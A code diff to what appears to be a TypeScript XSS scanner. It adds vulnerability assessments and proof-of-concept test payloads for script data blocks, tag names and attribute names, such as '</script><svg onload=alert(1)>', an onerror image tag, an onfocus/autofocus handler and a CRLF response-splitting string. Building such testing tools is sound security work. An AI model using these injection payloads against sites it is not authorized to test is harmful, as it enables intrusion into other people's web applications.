@@ -42,6 +42,45 @@ function hasClosingTagBreakout(chars: string[]): boolean {
   return chars.some(c => /^<\/[a-z]+>$/i.test(c));
 }
 
+// Contexts added for script data blocks and tag/attribute name positions. Kept apart from
+// the main assessment/payload chains so those stay readable.
+function nameOrDataBlockAssessment(canonical: string, chars: string[]): string | undefined {
+  if (canonical === CONTEXT.SCRIPT_DATA_BLOCK) {
+    if (chars.includes('<') && chars.includes('/')) return "Script data block escape via `</script>`";
+    return "Non-executable script block reflection (needs `</script>` escape)";
+  }
+  if (canonical === CONTEXT.TAG_NAME) {
+    if (chars.includes('=')) return "Tag name control — element and handler injection";
+    return "Tag name reflection";
+  }
+  if (canonical === CONTEXT.ATTRIBUTE_NAME) {
+    if (chars.includes('=')) return "Attribute name control — event handler injection";
+    return "Attribute name reflection";
+  }
+  return undefined;
+}
+
+function nameOrDataBlockPayload(
+  canonical: string, chars: string[], context: string
+): string | undefined {
+  const sep = [' ', '/', '\t', '\n'].find(c => chars.includes(c));
+  const sepText = sep === '/' ? '/' : ' ';
+  if (canonical === CONTEXT.SCRIPT_DATA_BLOCK) {
+    return chars.includes('<') && chars.includes('/') ? `</script><svg onload=alert(1)>` : undefined;
+  }
+  if (canonical === CONTEXT.TAG_NAME) {
+    if (sep && chars.includes('=')) return `img${sepText}src=x${sepText}onerror=alert(1)${sepText}x`;
+    return undefined;
+  }
+  if (canonical === CONTEXT.ATTRIBUTE_NAME) {
+    const partial = context.toLowerCase().includes('(partial)');
+    if (sep && chars.includes('=')) return `x${sepText}onfocus=alert(1)${sepText}autofocus${sepText}x`;
+    if (!partial && chars.includes('=')) return `onfocus=alert(1)`;
+    return undefined;
+  }
+  return undefined;
+}
+
 function generateAssessment(
   context: string,
   chars: string[],
@@ -54,6 +93,8 @@ function generateAssessment(
   const hasLt = chars.includes('<');
   const quote = chars.includes('"') ? '"' : "'";
 
+  const nameOrBlock = nameOrDataBlockAssessment(canonical, chars);
+  if (nameOrBlock) return nameOrBlock;
   if (canonical === CONTEXT.RESPONSE_SPLITTING) {
     return "CRLF injection — full response splitting possible";
   }
@@ -204,6 +245,10 @@ function generateTestPayload(
   const hasLt = chars.includes('<');
   const quote = chars.includes('"') ? '"' : "'";
 
+  if (canonical === CONTEXT.SCRIPT_DATA_BLOCK || canonical === CONTEXT.TAG_NAME
+      || canonical === CONTEXT.ATTRIBUTE_NAME) {
+    return nameOrDataBlockPayload(canonical, chars, context);
+  }
   if (canonical === CONTEXT.RESPONSE_SPLITTING) {
     return `%0d%0aContent-Type: text/html%0d%0a%0d%0a<script>alert(1)</script>`;
   }
